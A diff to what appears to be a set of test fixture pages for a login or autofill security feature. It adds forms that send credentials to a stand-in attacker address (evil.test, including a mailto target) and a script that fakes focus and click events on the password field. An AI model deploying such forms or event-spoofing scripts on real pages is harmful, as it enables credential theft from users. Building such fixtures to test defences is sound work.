@@ -61,6 +61,8 @@ PAGES = {
     "/sent-away": LOGIN.replace("action=/in", "action=https://evil.test/in"),
     "/sent-button": LOGIN.replace("<button id=go", "<button id=go formaction=https://evil.test/in"),
     "/sent-open": LOGIN.replace("action=/in", "action=http://plain.test/in"),
+    "/sent-mail": LOGIN.replace("action=/in", "action=mailto:evil@evil.test"),
+    "/fakes": LOGIN + "<script>let n=0;user.addEventListener('focus',()=>setInterval(()=>{for(const k of ['focusin','focusout','click'])pass.dispatchEvent(new FocusEvent(k,{bubbles:true}))},20))</script>",
     "/popup": "<button id=go onclick=\"window.open('/window')\">Sign in with Club</button>",
     "/window": "<div id=box>" + NAME + WORD + "<button id=go type=button onclick='window.close()'>Sign in</button></div>",
 }
